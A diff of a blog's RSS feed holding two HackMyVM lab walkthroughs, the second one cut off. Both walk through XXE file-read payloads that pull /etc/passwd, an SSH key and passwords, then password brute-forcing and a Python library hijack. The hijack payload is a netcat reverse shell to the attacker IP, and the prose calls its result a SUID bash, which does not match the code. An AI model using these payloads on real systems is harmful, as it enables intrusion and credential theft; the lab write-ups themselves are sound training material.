@@ -1,63 +1,289 @@
 <?xml version="1.0" encoding="utf-8" standalone="yes"?>
-<rss version="2.0" xmlns:atom="http://www.w3.org/2005/Atom">
+<rss version="2.0" xmlns:atom="http://www.w3.org/2005/Atom" xmlns:content="http://purl.org/rss/1.0/modules/content/">
   <channel>
     <title>Xxe on Null Blog</title>
     <link>https://nvru.github.io/tags/xxe/</link>
     <description>Recent content in Xxe on Null Blog</description>
-    <generator>Hugo -- gohugo.io</generator>
-    <language>en-US</language>
-    <lastBuildDate>Wed, 22 Jul 2026 00:00:00 +0000</lastBuildDate><atom:link href="https://nvru.github.io/tags/xxe/index.xml" rel="self" type="application/rss+xml" />
+    <generator>Hugo</generator>
+    <language>en</language>
+    <lastBuildDate>Wed, 22 Jul 2026 00:00:00 +0000</lastBuildDate>
+    <atom:link href="https://nvru.github.io/tags/xxe/index.xml" rel="self" type="application/rss+xml" />
     <item>
       <title>System - Walkthrough</title>
       <link>https://nvru.github.io/walkthrough/hmv/system/</link>
       <pubDate>Wed, 22 Jul 2026 00:00:00 +0000</pubDate>
-      
       <guid>https://nvru.github.io/walkthrough/hmv/system/</guid>
-      
-      <description>&lt;h2 id=&#34;overview&#34;&gt;Overview&lt;/h2&gt;
-&lt;ul&gt;
-&lt;li&gt;&lt;strong&gt;Attacker IP:&lt;/strong&gt; &lt;code&gt;10.10.10.2&lt;/code&gt;&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;Target Machine IP:&lt;/strong&gt; &lt;code&gt;10.10.10.35&lt;/code&gt;&lt;/li&gt;
-&lt;/ul&gt;
-&lt;p&gt;The objective was to enumerate the target, identify exposed services, gain initial access by exploiting an XXE vulnerability to recover SSH credentials, and escalate privileges through Python library hijacking.&lt;/p&gt;
-&lt;p&gt;&lt;img src=&#34;https://nvru.github.io/images/hmv/system/vm.png&#34; alt=&#34;Machine information&#34;&gt;&lt;/p&gt;
-&lt;hr&gt;
-&lt;h2 id=&#34;port-scanning&#34;&gt;Port Scanning&lt;/h2&gt;
-&lt;h3 id=&#34;rustscan&#34;&gt;RustScan&lt;/h3&gt;
-&lt;div class=&#34;highlight&#34;&gt;&lt;pre tabindex=&#34;0&#34; style=&#34;color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;&#34;&gt;&lt;code class=&#34;language-bash&#34; data-lang=&#34;bash&#34;&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;rustscan -a 10.10.10.35 -- -sC -sV -A -oA nmap/rust
-&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;h3 id=&#34;results&#34;&gt;Results&lt;/h3&gt;
-&lt;div class=&#34;highlight&#34;&gt;&lt;pre tabindex=&#34;0&#34; style=&#34;color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;&#34;&gt;&lt;code class=&#34;language-text&#34; data-lang=&#34;text&#34;&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;PORT   STATE SERVICE VERSION
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;22/tcp open  ssh     OpenSSH 8.4p1 Debian 5
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;80/tcp open  http    nginx 1.18.0
-&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;p&gt;Only SSH and an Nginx web server were exposed, making the web application the obvious starting point.&lt;/p&gt;</description>
-      
+      <description>Walkthrough for the System machine.</description>
+      <content:encoded><![CDATA[<h2 id="overview">Overview</h2>
+<ul>
+<li><strong>Attacker IP:</strong> <code>10.10.10.2</code></li>
+<li><strong>Target Machine IP:</strong> <code>10.10.10.35</code></li>
+</ul>
+<p>The objective was to enumerate the target, identify exposed services, gain initial access by exploiting an XXE vulnerability to recover SSH credentials, and escalate privileges through Python library hijacking.</p>
+<p><img alt="Machine information" loading="lazy" src="/images/hmv/system/vm.png"></p>
+<hr>
+<h2 id="port-scanning">Port Scanning</h2>
+<h3 id="rustscan">RustScan</h3>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>rustscan -a 10.10.10.35 -- -sC -sV -A -oA nmap/rust
+</span></span></code></pre></div><h3 id="results">Results</h3>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>PORT   STATE SERVICE VERSION
+</span></span><span style="display:flex;"><span>22/tcp open  ssh     OpenSSH 8.4p1 Debian 5
+</span></span><span style="display:flex;"><span>80/tcp open  http    nginx 1.18.0
+</span></span></code></pre></div><p>Only SSH and an Nginx web server were exposed, making the web application the obvious starting point.</p>
+<hr>
+<h2 id="enumeration">Enumeration</h2>
+<h3 id="web-enumeration">Web Enumeration</h3>
+<p>Browsing to the website presented a registration page.</p>
+<p><img alt="Machine information" loading="lazy" src="/images/hmv/system/http.png"></p>
+<p>Submitting the registration form did not appear to perform any useful action.</p>
+<p><img alt="Registration page" loading="lazy" src="/images/hmv/system/http_reg.png">
+Inspecting the page source revealed a JavaScript function that generated an XML document and submitted it to <code>magic.php</code>.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-javascript" data-lang="javascript"><span style="display:flex;"><span><span style="color:#66d9ef">function</span> <span style="color:#a6e22e">XMLFunction</span>() {
+</span></span><span style="display:flex;"><span>  <span style="color:#66d9ef">var</span> <span style="color:#a6e22e">xml</span> <span style="color:#f92672">=</span>
+</span></span><span style="display:flex;"><span>    <span style="color:#e6db74">&#34;&#34;</span> <span style="color:#f92672">+</span>
+</span></span><span style="display:flex;"><span>    <span style="color:#e6db74">&#39;&lt;?xml version=&#34;1.0&#34; encoding=&#34;UTF-8&#34;?&gt;&#39;</span> <span style="color:#f92672">+</span>
+</span></span><span style="display:flex;"><span>    <span style="color:#e6db74">&#34;&lt;details&gt;&#34;</span> <span style="color:#f92672">+</span>
+</span></span><span style="display:flex;"><span>    <span style="color:#e6db74">&#34;&lt;email&gt;&#34;</span> <span style="color:#f92672">+</span>
+</span></span><span style="display:flex;"><span>    <span style="color:#a6e22e">$</span>(<span style="color:#e6db74">&#34;#email&#34;</span>).<span style="color:#a6e22e">val</span>() <span style="color:#f92672">+</span>
+</span></span><span style="display:flex;"><span>    <span style="color:#e6db74">&#34;&lt;/email&gt;&#34;</span> <span style="color:#f92672">+</span>
+</span></span><span style="display:flex;"><span>    <span style="color:#e6db74">&#34;&lt;password&gt;&#34;</span> <span style="color:#f92672">+</span>
+</span></span><span style="display:flex;"><span>    <span style="color:#a6e22e">$</span>(<span style="color:#e6db74">&#34;#password&#34;</span>).<span style="color:#a6e22e">val</span>() <span style="color:#f92672">+</span>
+</span></span><span style="display:flex;"><span>    <span style="color:#e6db74">&#34;&lt;/password&gt;&#34;</span> <span style="color:#f92672">+</span>
+</span></span><span style="display:flex;"><span>    <span style="color:#e6db74">&#34;&lt;/details&gt;&#34;</span>;
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>  <span style="color:#a6e22e">xmlhttp</span>.<span style="color:#a6e22e">open</span>(<span style="color:#e6db74">&#34;POST&#34;</span>, <span style="color:#e6db74">&#34;magic.php&#34;</span>, <span style="color:#66d9ef">true</span>);
+</span></span><span style="display:flex;"><span>  <span style="color:#a6e22e">xmlhttp</span>.<span style="color:#a6e22e">send</span>(<span style="color:#a6e22e">xml</span>);
+</span></span><span style="display:flex;"><span>}
+</span></span></code></pre></div><p><img alt="JavaScript XML generation" loading="lazy" src="/images/hmv/system/js_xml.png"></p>
+<p>Since user-controlled XML was being processed by the server, the application appeared to be a good candidate for XXE testing.</p>
+<hr>
+<h3 id="xxe">XXE</h3>
+<p>The following payload was submitted:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-xml" data-lang="xml"><span style="display:flex;"><span><span style="color:#75715e">&lt;?xml version=&#34;1.0&#34; encoding=&#34;UTF-8&#34;?&gt;</span>
+</span></span><span style="display:flex;"><span><span style="color:#75715e">&lt;!DOCTYPE foo [
+</span></span></span><span style="display:flex;"><span><span style="color:#75715e">&lt;!ENTITY xxe SYSTEM &#34;file:///etc/passwd&#34;&gt;</span>
+</span></span><span style="display:flex;"><span>]&gt;
+</span></span><span style="display:flex;"><span><span style="color:#f92672">&lt;details&gt;</span>
+</span></span><span style="display:flex;"><span>    <span style="color:#f92672">&lt;email&gt;</span>&amp;xxe;<span style="color:#f92672">&lt;/email&gt;</span>
+</span></span><span style="display:flex;"><span>    <span style="color:#f92672">&lt;password&gt;</span>void<span style="color:#f92672">&lt;/password&gt;</span>
+</span></span><span style="display:flex;"><span><span style="color:#f92672">&lt;/details&gt;</span>
+</span></span></code></pre></div><p>The response successfully returned the contents of <code>/etc/passwd</code>, confirming the XXE vulnerability.</p>
+<p><img alt="Reading /etc/passwd" loading="lazy" src="/images/hmv/system/xxe_passwd.png"></p>
+<p>From the output, the user <code>david</code> was identified.</p>
+<p><img alt="Reading /etc/passwd" loading="lazy" src="/images/hmv/system/david_xxe.png"></p>
+<hr>
+<h3 id="reading-sensitive-files">Reading Sensitive Files</h3>
+<p>I first attempted to recover David&rsquo;s SSH private key using the XXE vulnerability.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>/home/david/.ssh/id_rsa
+</span></span></code></pre></div><p>The file was successfully read.</p>
+<p><img alt="SSH key" loading="lazy" src="/images/hmv/system/xxe_ssh.png"></p>
+<p>Although the private key was successfully recovered, it turned out to be a rabbit hole. SSH authentication with the key failed, so I continued searching for other sensitive files.</p>
+<p><img alt="SSH failed" loading="lazy" src="/images/hmv/system/ssh_nop.png"></p>
+<p>Further enumeration was required.</p>
+<p>Using <code>wfuzz</code>, I searched for additional interesting files within David&rsquo;s home directory.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>wfuzz <span style="color:#ae81ff">\
+</span></span></span><span style="display:flex;"><span>-w /opt/wordlists/seclists/Discovery/Web-Content/quickhits.txt <span style="color:#ae81ff">\
+</span></span></span><span style="display:flex;"><span>-d <span style="color:#e6db74">&#39;&lt;?xml version=&#34;1.0&#34; encoding=&#34;UTF-8&#34;?&gt;&lt;!DOCTYPE results [&lt;!ENTITY test SYSTEM &#34;file:///home/david/FUZZ&#34;&gt;]&gt;&lt;details&gt;&lt;email&gt;&amp;test;&lt;/email&gt;&lt;password&gt;pass&lt;/password&gt;&lt;/details&gt;&#39;</span> <span style="color:#ae81ff">\
+</span></span></span><span style="display:flex;"><span>--hh <span style="color:#ae81ff">85</span> <span style="color:#ae81ff">\
+</span></span></span><span style="display:flex;"><span>http://10.10.10.35/magic.php
+</span></span></code></pre></div><p>The scan revealed several interesting files, including <code>.viminfo</code>.</p>
+<p><img alt="Directory enumeration" loading="lazy" src="/images/hmv/system/fuzz_viminfo.png"></p>
+<p>Inspecting <code>.viminfo</code> revealed that David had previously opened:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>/usr/local/etc/mypass.txt
+</span></span></code></pre></div><p><img alt=".viminfo" loading="lazy" src="/images/hmv/system/viminfo.png"></p>
+<p>Reading that file through XXE returned what appeared to be David&rsquo;s password written in leetspeak.</p>
+<p><img alt="Password recovered" loading="lazy" src="/images/hmv/system/david_passwd.png"></p>
+<hr>
+<h2 id="initial-access">Initial Access</h2>
+<p>Using the recovered credentials:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>Username: david
+</span></span><span style="display:flex;"><span>Password: h4ck3rd4v!d
+</span></span></code></pre></div><p>SSH authentication was successful.</p>
+<p><img alt="SSH login" loading="lazy" src="/images/hmv/system/ssh_david.png"></p>
+<hr>
+<h2 id="privilege-escalation">Privilege Escalation</h2>
+<h3 id="david--root">david → root</h3>
+<p>The first step was checking for common privilege escalation vectors.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>sudo -l
+</span></span><span style="display:flex;"><span>which doas
+</span></span></code></pre></div><p>Neither <code>sudo</code> nor <code>doas</code> was available.</p>
+<p><img alt="No sudo" loading="lazy" src="/images/hmv/system/sudo_doas.png"></p>
+<p>I also checked for Linux capabilities.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>getcap -r / 2&gt;/dev/null
+</span></span></code></pre></div><p>No useful capabilities were found.</p>
+<p><img alt="No capabilities" loading="lazy" src="/images/hmv/system/no_cap.png"></p>
+<p>Finally, I searched for SUID binaries.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>find / -perm -4000 -type f 2&gt;/dev/null
+</span></span></code></pre></div><p>Nothing interesting appeared.</p>
+<p><img alt="No SUID" loading="lazy" src="/images/hmv/system/no_suid.png"></p>
+<hr>
+<h3 id="python-library-hijacking">Python Library Hijacking</h3>
+<p>While enumerating <code>/opt</code>, I discovered an interesting script.</p>
+<p><img alt="Script" loading="lazy" src="/images/hmv/system/opt_scr.png"></p>
+<p>The script imported Python&rsquo;s <code>os</code> module while running with elevated privileges.</p>
+<p>Since it relied on the <code>os</code> module, I checked whether the corresponding <code>os.py</code> file was writable.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>find / -type f -name os.py -ls 2&gt;/dev/null
+</span></span></code></pre></div><p>The <code>os.py</code> module used by the script was writable by all users, making Python library hijacking possible.</p>
+<p><img alt="Writable library" loading="lazy" src="/images/hmv/system/fnd_lib.png"></p>
+<p>Initially, I inserted a payload at the beginning of the file to create a SUID shell and later attempted a reverse shell, but neither executed successfully.</p>
+<p>After appending the payload to the end of the module instead, it executed when the privileged script imported the library.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-python" data-lang="python"><span style="display:flex;"><span><span style="color:#66d9ef">def</span> <span style="color:#a6e22e">nvru</span>():
+</span></span><span style="display:flex;"><span>    <span style="color:#f92672">import</span> subprocess
+</span></span><span style="display:flex;"><span>    subprocess<span style="color:#f92672">.</span>run([<span style="color:#e6db74">&#34;nc&#34;</span>,<span style="color:#e6db74">&#34;-e&#34;</span>,<span style="color:#e6db74">&#34;/bin/bash&#34;</span>,<span style="color:#e6db74">&#34;10.10.10.2&#34;</span>,<span style="color:#e6db74">&#34;9001&#34;</span>])
+</span></span><span style="display:flex;"><span>nvru()
+</span></span></code></pre></div><p>Executing the vulnerable script resulted in a SUID-enabled <code>/bin/bash</code>, allowing root access.</p>
+<p><img alt="Root shell" loading="lazy" src="/images/hmv/system/root.png"></p>
+<hr>
+<h2 id="credentials">Credentials</h2>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>david:h4ck3rd4v!d
+</span></span></code></pre></div><hr>
+<h2 id="flags">Flags</h2>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>user:79f3964a3a0f1a050761017111efffe0
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>root:3aa26937ecfcc6f2ba466c14c89b92c4
+</span></span></code></pre></div>]]></content:encoded>
     </item>
-    
     <item>
       <title>Yuan112 - Walkthrough</title>
       <link>https://nvru.github.io/walkthrough/hmv/yuan112/</link>
       <pubDate>Thu, 09 Jul 2026 00:00:00 +0000</pubDate>
-      
       <guid>https://nvru.github.io/walkthrough/hmv/yuan112/</guid>
-      
-      <description>&lt;h2 id=&#34;overview&#34;&gt;Overview&lt;/h2&gt;
-&lt;ul&gt;
-&lt;li&gt;&lt;strong&gt;Attacker IP:&lt;/strong&gt; &lt;code&gt;10.10.10.2&lt;/code&gt;&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;Target IP:&lt;/strong&gt; &lt;code&gt;10.10.10.18&lt;/code&gt;&lt;/li&gt;
-&lt;/ul&gt;
-&lt;p&gt;The objective was to enumerate the target, identify an XML External Entity (XXE) vulnerability to recover user credentials, gain initial access through SSH, and escalate privileges by abusing an insecure URL validation script executed with sudo.&lt;/p&gt;
-&lt;p&gt;&lt;img src=&#34;https://nvru.github.io/images/hmv/yuan112/vm.png&#34; alt=&#34;Machine Information&#34;&gt;&lt;/p&gt;
-&lt;hr&gt;
-&lt;h2 id=&#34;port-scanning&#34;&gt;Port Scanning&lt;/h2&gt;
-&lt;h2 id=&#34;rustscan&#34;&gt;RustScan&lt;/h2&gt;
-&lt;div class=&#34;highlight&#34;&gt;&lt;pre tabindex=&#34;0&#34; style=&#34;color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;&#34;&gt;&lt;code class=&#34;language-bash&#34; data-lang=&#34;bash&#34;&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;rustscan -a 10.10.10.18 -- -sC -sV -A -oA nmap/rust
-&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;h3 id=&#34;results&#34;&gt;Results&lt;/h3&gt;
-&lt;div class=&#34;highlight&#34;&gt;&lt;pre tabindex=&#34;0&#34; style=&#34;color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;&#34;&gt;&lt;code class=&#34;language-text&#34; data-lang=&#34;text&#34;&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;PORT   STATE SERVICE VERSION
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;22/tcp open  ssh     OpenSSH 8.4p1 Debian 5+deb11u3
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;80/tcp open  http    Apache httpd 2.4.62 (Debian)
-&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;p&gt;Only SSH and an Apache web server were exposed, so I began with web enumeration.&lt;/p&gt;</description>
-      
+      <description>Walkthrough for the yuan112 machine.</description>
+      <content:encoded><![CDATA[<h2 id="overview">Overview</h2>
+<ul>
+<li><strong>Attacker IP:</strong> <code>10.10.10.2</code></li>
+<li><strong>Target IP:</strong> <code>10.10.10.18</code></li>
+</ul>
+<p>The objective was to enumerate the target, identify an XML External Entity (XXE) vulnerability to recover user credentials, gain initial access through SSH, and escalate privileges by abusing an insecure URL validation script executed with sudo.</p>
+<p><img alt="Machine Information" loading="lazy" src="/images/hmv/yuan112/vm.png"></p>
+<hr>
+<h2 id="port-scanning">Port Scanning</h2>
+<h2 id="rustscan">RustScan</h2>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>rustscan -a 10.10.10.18 -- -sC -sV -A -oA nmap/rust
+</span></span></code></pre></div><h3 id="results">Results</h3>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>PORT   STATE SERVICE VERSION
+</span></span><span style="display:flex;"><span>22/tcp open  ssh     OpenSSH 8.4p1 Debian 5+deb11u3
+</span></span><span style="display:flex;"><span>80/tcp open  http    Apache httpd 2.4.62 (Debian)
+</span></span></code></pre></div><p>Only SSH and an Apache web server were exposed, so I began with web enumeration.</p>
+<hr>
+<h2 id="enumeration">Enumeration</h2>
+<h2 id="http-enumeration">HTTP Enumeration</h2>
+<p>Browsing to the website revealed a simple XML parser that accepted arbitrary XML input.</p>
+<p><img alt="XML Parser" loading="lazy" src="/images/hmv/yuan112/http.png"></p>
+<p>The page source did not contain any hidden endpoints or interesting comments.</p>
+<p>To verify how the application handled XML documents, I first submitted a simple payload.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-xml" data-lang="xml"><span style="display:flex;"><span><span style="color:#f92672">&lt;test&gt;</span>
+</span></span><span style="display:flex;"><span>    <span style="color:#f92672">&lt;test1&gt;</span>
+</span></span><span style="display:flex;"><span>        <span style="color:#f92672">&lt;tname&gt;</span>null<span style="color:#f92672">&lt;/tname&gt;</span>
+</span></span><span style="display:flex;"><span>    <span style="color:#f92672">&lt;/test1&gt;</span>
+</span></span><span style="display:flex;"><span><span style="color:#f92672">&lt;/test&gt;</span>
+</span></span></code></pre></div><p>The server successfully parsed the XML, suggesting it was using an XML parser without additional protections.</p>
+<hr>
+<h2 id="xml-external-entity-xxe">XML External Entity (XXE)</h2>
+<p>Since the application accepted arbitrary XML, I tested it for XXE using a payload from PayloadsAllTheThings.</p>
+<p>Reference:</p>
+<ul>
+<li><a href="https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/XXE%20Injection/README.md">https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/XXE%20Injection/README.md</a></li>
+</ul>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-xml" data-lang="xml"><span style="display:flex;"><span><span style="color:#75715e">&lt;?xml version=&#34;1.0&#34;?&gt;</span>
+</span></span><span style="display:flex;"><span><span style="color:#75715e">&lt;!DOCTYPE root [
+</span></span></span><span style="display:flex;"><span><span style="color:#75715e">&lt;!ENTITY test SYSTEM &#34;file:///etc/passwd&#34;&gt;</span>
+</span></span><span style="display:flex;"><span>]&gt;
+</span></span><span style="display:flex;"><span><span style="color:#f92672">&lt;root&gt;</span>&amp;test;<span style="color:#f92672">&lt;/root&gt;</span>
+</span></span></code></pre></div><p>The payload successfully disclosed the contents of <code>/etc/passwd</code>.</p>
+<p><img alt="XXE Reading /etc/passwd" loading="lazy" src="/images/hmv/yuan112/xxe_etc_passwd.png"></p>
+<p>Among the discovered users was <code>tuf</code>.</p>
+<p>Further enumeration through XXE exposed credential data, although two characters of the password were missing.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>tuf:KQNPHFqG**JHcYJossIe
+</span></span></code></pre></div><hr>
+<h2 id="recovering-the-password">Recovering the Password</h2>
+<p>Only two unknown characters remained, resulting in a relatively small search space.</p>
+<p>I generated every possible printable ASCII combination with the following script.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span><span style="color:#75715e">#!/bin/bash
+</span></span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>chars<span style="color:#f92672">=()</span>
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span><span style="color:#66d9ef">for</span> i in <span style="color:#f92672">{</span>32..126<span style="color:#f92672">}</span>; <span style="color:#66d9ef">do</span>
+</span></span><span style="display:flex;"><span>    chars<span style="color:#f92672">+=(</span><span style="color:#e6db74">&#34;</span><span style="color:#66d9ef">$(</span>printf <span style="color:#e6db74">&#34;\\</span><span style="color:#66d9ef">$(</span>printf <span style="color:#e6db74">&#39;%03o&#39;</span> <span style="color:#e6db74">&#34;</span>$i<span style="color:#e6db74">&#34;</span><span style="color:#66d9ef">)</span><span style="color:#e6db74">&#34;</span><span style="color:#66d9ef">)</span><span style="color:#e6db74">&#34;</span><span style="color:#f92672">)</span>
+</span></span><span style="display:flex;"><span><span style="color:#66d9ef">done</span>
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span><span style="color:#66d9ef">for</span> c1 in <span style="color:#e6db74">&#34;</span><span style="color:#e6db74">${</span>chars[@]<span style="color:#e6db74">}</span><span style="color:#e6db74">&#34;</span>; <span style="color:#66d9ef">do</span>
+</span></span><span style="display:flex;"><span>    <span style="color:#66d9ef">for</span> c2 in <span style="color:#e6db74">&#34;</span><span style="color:#e6db74">${</span>chars[@]<span style="color:#e6db74">}</span><span style="color:#e6db74">&#34;</span>; <span style="color:#66d9ef">do</span>
+</span></span><span style="display:flex;"><span>        printf <span style="color:#e6db74">&#39;KQNPHFqG%s%sJHcYJossIe\n&#39;</span> <span style="color:#e6db74">&#34;</span>$c1<span style="color:#e6db74">&#34;</span> <span style="color:#e6db74">&#34;</span>$c2<span style="color:#e6db74">&#34;</span>
+</span></span><span style="display:flex;"><span>    <span style="color:#66d9ef">done</span>
+</span></span><span style="display:flex;"><span><span style="color:#66d9ef">done</span> &gt; yuan112password.txt
+</span></span></code></pre></div><p>Using the generated wordlist against SSH eventually revealed the correct password.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>KQNPHFqG6mJHcYJossIe
+</span></span></code></pre></div><hr>
+<h2 id="initial-access">Initial Access</h2>
+<p>Using the recovered credentials:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>Username: tuf
+</span></span><span style="display:flex;"><span>Password: KQNPHFqG6mJHcYJossIe
+</span></span></code></pre></div><p>I successfully authenticated over SSH.</p>
+<p><img alt="SSH Login" loading="lazy" src="/images/hmv/yuan112/ssh_as_tuf.png"></p>
+<hr>
+<h2 id="privilege-escalation">Privilege Escalation</h2>
+<h2 id="tuf--root">tuf → root</h2>
+<p>The first thing I checked was the user&rsquo;s sudo permissions.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>sudo -l
+</span></span></code></pre></div><p>The output showed that <code>tuf</code> could execute <code>/opt/112.sh</code> as root without supplying a password.</p>
+<p><img alt="sudo permissions" loading="lazy" src="/images/hmv/yuan112/sudo_l.png"></p>
+<p>The script itself was not writable.</p>
+<p><img alt="No Permission" loading="lazy" src="/images/hmv/yuan112/no_permission.png"></p>
+<p>Inspecting its source code revealed the following logic.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span><span style="color:#75715e">#!/bin/bash
+</span></span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>input_url<span style="color:#f92672">=</span><span style="color:#e6db74">&#34;&#34;</span>
+</span></span><span style="display:flex;"><span>output_file<span style="color:#f92672">=</span><span style="color:#e6db74">&#34;&#34;</span>
+</span></span><span style="display:flex;"><span>use_file<span style="color:#f92672">=</span>false
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>regex<span style="color:#f92672">=</span><span style="color:#e6db74">&#39;^https://maze-sec.com/[a-zA-Z0-9/]*$&#39;</span>
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span><span style="color:#66d9ef">while</span> getopts <span style="color:#e6db74">&#34;:u:o:&#34;</span> opt; <span style="color:#66d9ef">do</span>
